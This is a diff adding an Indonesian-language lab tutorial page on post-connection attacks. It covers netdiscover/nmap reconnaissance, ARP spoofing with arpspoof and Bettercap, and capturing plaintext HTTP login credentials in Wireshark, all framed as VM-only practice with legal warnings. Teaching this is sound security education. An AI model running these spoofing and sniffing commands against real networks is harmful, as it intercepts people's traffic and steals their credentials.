@@ -1,0 +1,317 @@
+<!doctype html>
+<html lang="id">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Post-Connection Attack — Simulasi (Ethical Hacking Academy)</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700&display=swap" rel="stylesheet">
+  <meta name="description" content="Panduan post-connection attack dalam lingkungan simulasi VM (edukatif & etis)." />
+  <style>
+    :root{--bg:#07080a;--panel:#0e1418;--muted:#9aa4ad;--accent:#7c3aed;--accent-2:#06b6d4}
+    *{box-sizing:border-box}
+    body{margin:0;font-family:Inter,system-ui,Arial,sans-serif;background:linear-gradient(180deg,var(--bg),#041017);color:#e6eef6;padding:28px}
+    .container{max-width:980px;margin:0 auto}
+    header{display:flex;align-items:center;gap:14px;margin-bottom:18px}
+    .logo{width:52px;height:52px;border-radius:10px;background:linear-gradient(135deg,var(--accent),var(--accent-2));display:flex;align-items:center;justify-content:center;color:#071019;font-weight:800}
+    h1{margin:0 0 6px 0;font-size:22px}
+    p.lead{color:var(--muted);margin:0 0 14px}
+    .card{background:linear-gradient(180deg,rgba(255,255,255,0.02),transparent);border:1px solid rgba(255,255,255,0.03);padding:16px;border-radius:12px;margin-bottom:14px}
+    h2{margin:0 0 10px}
+    pre{background:#0b1220;color:#dbeafe;padding:12px;border-radius:8px;overflow:auto}
+    code{background:rgba(255,255,255,0.02);padding:2px 6px;border-radius:6px}
+    .muted{color:var(--muted)}
+    .grid{display:grid;grid-template-columns:1fr 320px;gap:18px}
+    aside .card{position:sticky;top:24px}
+    .emoji{font-size:20px;margin-right:6px}
+    table{width:100%;border-collapse:collapse;margin-top:8px}
+    table th, table td{border:1px solid rgba(255,255,255,0.03);padding:8px;text-align:left}
+    .btn{display:inline-block;background:linear-gradient(90deg,var(--accent),var(--accent-2));color:#071019;padding:8px 12px;border-radius:8px;text-decoration:none;font-weight:700}
+    footer{text-align:center;color:var(--muted);margin-top:20px;font-size:13px}
+    @media (max-width:980px){.grid{grid-template-columns:1fr}aside .card{position:static}}
+  </style>
+</head>
+<body>
+  <div class="container">
+    <header>
+      <div class="logo">👁️‍🗨️</div>
+      <div>
+        <h1>Post‑Connection Attack</h1>
+        <p class="lead">Apa itu post‑connection attack</p>
+      </div>
+    </header>
+
+    <main class="grid">
+      <section>
+        <article class="card">
+          <h2>📌 Definisi Singkat</h2>
+          <p><strong>Post‑connection attack</strong> adalah serangan yang dilakukan setelah Anda sudah berhasil <em>terhubung</em> ke jaringan target. Dalam posisi ini Anda bisa:</p>
+          <ul class="muted">
+            <li>🔍 Mengintip lalu lintas data (sniffing)</li>
+            <li>🧭 Menyerang klien lain di jaringan (ARP spoofing, DNS spoofing, dll)</li>
+            <li>✏️ Memanipulasi komunikasi antar perangkat</li>
+          </ul>
+        </article>
+
+        <article class="card">
+          <h2>❌ Tanpa USB Wi‑Fi? Bisa… tapi ada syaratnya</h2>
+          <p class="muted">Untuk post‑connection attack, USB Wi‑Fi <strong>tidak selalu diperlukan</strong>. Syarat utama: kamu harus <strong>benar‑benar berada di jaringan yang sama</strong> dengan target. Contoh situasi yang memungkinkan:</p>
+          <ul class="muted">
+            <li>🖥️ VM menyerang VM lain di host yang sama (gunakan jaringan virtual seperti NAT Network atau Host‑Only).</li>
+            <li>💻 Linux yang berjalan langsung di laptop (bukan VM) menyerang device lain di Wi‑Fi yang sama.</li>
+          </ul>
+          <p class="muted"><strong>Namun</strong>, jika kamu ingin VM menyerang perangkat fisik lain di jaringan Wi‑Fi nyata, maka kamu <strong>butuh USB Wi‑Fi adapter</strong> yang dipassthrough ke VM.</p>
+        </article>
+
+        <article class="card">
+          <h2>⚠️ Kenapa USB Wi‑Fi diperlukan di lapangan?</h2>
+          <ul class="muted">
+            <li>VM biasanya menggunakan interface virtual (NAT/bridge) -> tidak selalu menjadi anggota fisik dari jaringan Wi‑Fi.</li>
+            <li>Dengan USB Wi‑Fi yang disambungkan ke VM, VM dapat berinteraksi langsung pada layer fisik dan melakukan operasi seperti sniffing pada Wi‑Fi.</li>
+            <li>Tanpa adapter, VM hanya "nebeng" koneksi host dan tidak bisa menangkap traffic Wi‑Fi langsung.</li>
+          </ul>
+          <p class="muted">🔁 <em>Analogi:</em> Host laptop tinggal di "rumah A"; VM tanpa USB seperti tinggal di "rumah B" yang nebeng internet rumah A. VM dengan USB Wi‑Fi benar‑benar tinggal di rumah A.</p>
+        </article>
+
+        <article class="card">
+          <h2>🛑 Batasan: Hanya Simulasi VM ke VM</h2>
+          <p class="muted">Halaman ini fokus pada simulasi aman: <strong>VM menyerang VM lain</strong> di satu host. Semua kegiatan dilakukan pada jaringan virtual (NAT Network / Host‑Only) untuk menghindari dampak pada jaringan nyata.</p>
+        </article>
+
+        <article class="card">
+          <h2>🛠️ Pengaturan Jaringan VM (Simulasi)</h2>
+          <ol class="muted">
+            <li>Atur dua VM (Windows &amp; Kali) agar berada di <code>NAT Network</code> yang sama.</li>
+            <li>Jalankan kedua VM; pastikan keduanya mendapatkan alamat IP pada subnet yang sama (mis. 10.0.2.x).</li>
+            <li>Gunakan snapshot sebelum memulai eksperimen.</li>
+          </ol>
+        </article>
+
+        <article class="card">
+          <h2>🌐 Network Discovery — <code>netdiscover</code> (Contoh)</h2>
+          <p class="muted"><strong>netdiscover</strong> melakukan scan ARP cepat untuk menemukan IP dan MAC di subnet lokal. Gunakan ini untuk mengetahui perangkat yang hadir di jaringan simulasi.</p>
+          <pre><code># menjadi root
+sudo su
+
+# lihat interface dan IP lokal
+ifconfig
+
+# contoh menjalankan netdiscover pada interface eth0 (VM)
+netdiscover -i eth0 -r 10.0.2.0/24 -c 10
+
+# jika menggunakan USB Wi-Fi (wlan0) ganti interface
+netdiscover -i wlan0 -r 192.168.1.0/24</code></pre>
+          <p class="muted">Output akan menampilkan IP, MAC, dan vendor. Di lingkungan VM, Anda akan melihat alamat seperti 10.0.2.6 (Windows VM) dan gateway 10.0.2.1.</p>
+        </article>
+
+        <article class="card">
+          <h2>🗺️ Pemindaian Lanjutan — <code>nmap</code> (Contoh)</h2>
+          <p class="muted"><strong>nmap</strong> memberikan pemindaian port &amp; layanan. Gunakan untuk reconnaissance pada target VM (dengan izin/di lab Anda sendiri).</p>
+          <pre><code># jadi root
+sudo su
+
+# lihat interface
+ifconfig
+
+# scan seluruh subnet
+nmap 10.0.2.0/24
+
+# scan single host
+nmap -sV 10.0.2.6</code></pre>
+          <p class="muted">Contoh output akan menunjukkan port terbuka (mis. 22 ssh, 3389 RDP) dan layanan yang berjalan.</p>
+        </article>
+
+        <article class="card">
+          <h2>🔁 Verifikasi IP Windows (VM)</h2>
+          <p class="muted">Di Windows (target): buka Command Prompt dan jalankan:</p>
+          <pre><code>ipconfig</code></pre>
+          <p class="muted">Catat <code>IPv4 Address</code> dan <code>Default Gateway</code> untuk memastikan target yang akan diuji.</p>
+        </article>
+
+        <article class="card">
+          <h2>🧭 Perbandingan: <code>netdiscover</code> vs <code>nmap</code></h2>
+          <table>
+            <thead>
+              <tr><th>Tool</th><th>Fungsi Utama</th><th>Kelebihan</th></tr>
+            </thead>
+            <tbody>
+              <tr><td>netdiscover</td><td>ARP scan cepat (IP &amp; MAC)</td><td>Ringan dan cepat</td></tr>
+              <tr><td>nmap</td><td>Scan port, layanan, OS fingerprinting</td><td>Lengkap untuk reconnaissance</td></tr>
+            </tbody>
+          </table>
+        </article>
+
+        <article class="card">
+          <h2>⚖️ Etika &amp; Legal</h2>
+          <p class="muted">Semua langkah di halaman ini <strong>hanya</strong> boleh dilakukan pada jaringan yang Anda miliki atau yang Anda miliki izin eksplisit untuk menguji. Penggunaan teknik ini tanpa izin adalah melanggar hukum.</p>
+        </article>
+
+        <article class="card">
+          <h2>✅ Checklist Simulasi</h2>
+          <ul class="muted">
+            <li>🔲 Dua VM (Windows &amp; Kali) pada NAT Network yang sama</li>
+            <li>🔲 Snapshot VM sebelum eksperimen</li>
+            <li>🔲 Tools terinstal: netdiscover, nmap</li>
+            <li>🔲 Verifikasi IP target via <code>ipconfig</code> di Windows VM</li>
+          </ul>
+        </article>
+
+         <!-- BEGIN: Man-in-the-Middle Section (Added) -->
+        <article class="card">
+          <h2>🧍‍♂️ Man in the Middle (MITM)</h2>
+          <aside style="margin:8px 0;padding:10px;background:rgba(255,255,255,0.02);border-radius:8px;color:var(--muted)">
+            <strong>🧍‍♂️ Apa Itu Man in the Middle?</strong>
+          </aside>
+          <p class="muted">MITM (Man‑in‑the‑Middle) adalah teknik <strong>penyadapan dan manipulasi lalu lintas</strong> antara dua pihak, <strong>tanpa mereka sadari</strong>. Tujuannya bisa:</p>
+          <ul class="muted">
+            <li>🔍 Menyadap data login</li>
+            <li>🌐 Melihat traffic web</li>
+            <li>🧩 Menyisipkan sesuatu (mis. redirect, malware, dll)</li>
+          </ul>
+        </article>
+
+        <article class="card">
+          <h2>🕵️‍♂️ Skenario Singkat</h2>
+          <p class="muted">Ada tiga perangkat: <strong>💻 Komputer hacker</strong>, <strong>🎯 Komputer korban</strong>, dan <strong>📶 Router (WiFi)</strong>. Semua terhubung ke jaringan WiFi yang sama. Normalnya komunikasi berjalan: </p>
+          <pre><code>Client  →  Router  →  Internet
+Internet →  Router  →  Client</code></pre>
+          <p class="muted">Sebagai hacker, kita menempatkan diri di tengah:</p>
+          <pre><code>Client → 🧑‍💻 Hacker → Router → Internet
+Internet → Router → 🧑‍💻 Hacker → Client</code></pre>
+          <p class="muted">Agar ini berhasil, kita harus menipu dua pihak: korban percaya hacker adalah router, dan router percaya hacker adalah korban.</p>
+        </article>
+
+        <article class="card">
+          <h2>🧨 Bagaimana Menipunya? (ARP Spoofing)</h2>
+          <p class="muted">Kita menggunakan <strong>ARP Spoofing</strong> untuk memalsukan pemetaan IP → MAC di jaringan lokal sehingga trafik diarahkan melalui penyerang.</p>
+
+          <h3>🔄 Cara Kerja ARP (ringkas)</h3>
+          <ol class="muted">
+            <li>Komputer A mengirim ARP Request: "Siapa yang punya IP X?"</li>
+            <li>Pemilik IP X membalas dengan ARP Reply menyertakan MAC address.</li>
+            <li>Komputer A menyimpan pasangan IP↔MAC di ARP cache.</li>
+          </ol>
+
+          <aside style="margin:8px 0;padding:10px;background:rgba(255,255,255,0.02);border-radius:8px;color:var(--muted)">
+            <strong>⚗️ ARP Spoofing</strong>
+          </aside>
+
+          <h3>💊 Apa Itu ARP Spoofing</h3>
+          <p class="muted">ARP Spoofing (ARP Poisoning) memalsukan pesan ARP untuk membodohi perangkat agar mengirimkan data melalui penyerang — memungkinkan MITM.</p>
+
+          <h3>✅ Persiapan</h3>
+          <pre><code>sudo apt install dsniff</code></pre>
+          <p class="muted">Gunakan <code>netdiscover</code> atau <code>nmap</code> untuk menemukan IP korban &amp; router.</p>
+
+          <h3>🔧 Langkah‑langkah</h3>
+          <ol class="muted">
+            <li>Aktifkan IP forwarding:
+              <pre><code>echo 1 &gt; /proc/sys/net/ipv4/ip_forward
+# cek
+cat /proc/sys/net/ipv4/ip_forward</code></pre>
+            </li>
+            <li>Terminal 1 — menipu korban agar percaya router:
+              <pre><code>arpspoof -i eth0 -t [IP_KORBAN] [IP_ROUTER]
+# contoh
+arpspoof -i eth0 -t 10.0.2.6 10.0.2.1</code></pre>
+            </li>
+            <li>Terminal 2 — menipu router agar percaya korban:
+              <pre><code>arpspoof -i eth0 -t [IP_ROUTER] [IP_KORBAN]
+# contoh
+arpspoof -i eth0 -t 10.0.2.1 10.0.2.6</code></pre>
+            </li>
+          </ol>
+          <p class="muted">Jalankan kedua perintah bersamaan agar spoofing dua arah berjalan. Gunakan <code>Ctrl+C</code> untuk menghentikan.</p>
+        </article>
+
+        <article class="card">
+          <h2>🖥️ Verifikasi dari Mesin Korban (Windows)</h2>
+          <p class="muted">Di Windows, buka Command Prompt dan jalankan:</p>
+          <pre><code>arp -a</code></pre>
+          <p class="muted">Jika berhasil, MAC address router pada tabel ARP korban akan menunjukkan MAC penyerang.</p>
+        </article>
+
+        <article class="card">
+          <h2>🌊 Melihat Request &amp; Response dengan Wireshark</h2>
+          <h3>📌 Persiapan</h3>
+          <ol class="muted">
+            <li>Jadi root: <pre><code>sudo su</code></pre></li>
+            <li>Lakukan ARP spoofing seperti sebelumnya.</li>
+          </ol>
+
+          <h3>🔧 Langkah</h3>
+          <ol class="muted">
+            <li>Buka Wireshark: <pre><code>wireshark &amp;</code></pre></li>
+            <li>Pilih interface (eth0 atau wlan0).</li>
+            <li>Gunakan filter <code>http</code> atau <code>http.request.method == "POST"</code> untuk menemukan POST request.</li>
+            <li>Periksa bagian <strong>HTML Form URL Encoded</strong> untuk melihat data seperti <code>username=admin&amp;password=123456</code>.</li>
+          </ol>
+
+          <p class="muted">Catatan: Ini hanya bekerja untuk HTTP (tidak terenkripsi). HTTPS akan terenkripsi sehingga isi POST tidak bisa dibaca.</p>
+        </article>
+
+        <article class="card">
+          <h2>⚒️ MITM &amp; Sniffing dengan <strong>Bettercap</strong></h2>
+          <p class="muted">Bettercap adalah tool serbaguna untuk discovery, ARP spoofing, dan sniffing real‑time.</p>
+          <h3>Langkah singkat:</h3>
+          <pre><code># mulai bettercap pada interface
+bettercap -iface eth0
+
+# scan jaringan
+net.probe on
+net.show
+
+# konfigurasi ARP spoofing
+set arp.spoof.fullduplex true
+set arp.spoof.internal true
+set arp.spoof.targets 10.0.2.6
+arp.spoof on
+
+# mulai sniffing
+net.sniff on</code></pre>
+          <p class="muted">Hasil sniffing akan menampilkan HTTP POST yang berisi credential jika situs menggunakan HTTP.</p>
+        </article>
+
+        <article class="card">
+          <h2>🕵️ Uji Coba (Windows VM)</h2>
+          <ol class="muted">
+            <li>Buka browser korban dan kunjungi situs HTTP (mis. <code>http://unicornitems.com</code>).</li>
+            <li>Isi username &amp; password palsu lalu submit.</li>
+            <li>Periksa Bettercap / Wireshark untuk menemukan POST yang berisi <code>username=&amp;password=</code>.</li>
+          </ol>
+          <p class="muted">⚠️ Tidak akan berhasil pada HTTPS. Pada pelajaran berikutnya akan diperkenalkan teknik &amp; tools lanjutan untuk membantu memilah credential dalam lalu lintas besar.</p>
+        </article>
+
+        <article class="card">
+          <h2>💡 Tips &amp; Catatan</h2>
+          <ul class="muted">
+            <li>Ketik <code>help</code> di bettercap untuk melihat modul yang tersedia.</li>
+            <li>Contoh: <code>help arp.spoof</code></li>
+            <li>Selalu lakukan pada jaringan yang Anda miliki atau yang Anda miliki izin eksplisit.</li>
+          </ul>
+        </article>
+
+        <!-- END: Man-in-the-Middle Section -->
+
+      </section>
+
+      
+     <aside>
+        <div class="card">
+          <h3>Ringkasan Cepat ✨</h3>
+          <p class="muted">Post‑connection attack dilakukan setelah terhubung ke jaringan. Di lab: gunakan NAT Network untuk simulasi aman. Gunakan netdiscover/nmap untuk pemetaan. Jika ingin menyerang perangkat fisik di Wi‑Fi nyata, passthrough USB Wi‑Fi ke VM.</p>
+          <div style="margin-top:12px"><a class="btn" href="../home.html">Kembali ke Materi Lab</a></div>
+        </div>
+      </aside>
+
+       
+
+      </main>
+
+     
+
+    <footer>
+      &copy; 2025 Ethical Hacking Academy — Simulasi edukatif, patuhi hukum
+    </footer>
+  </div>
+</body>
+</html>
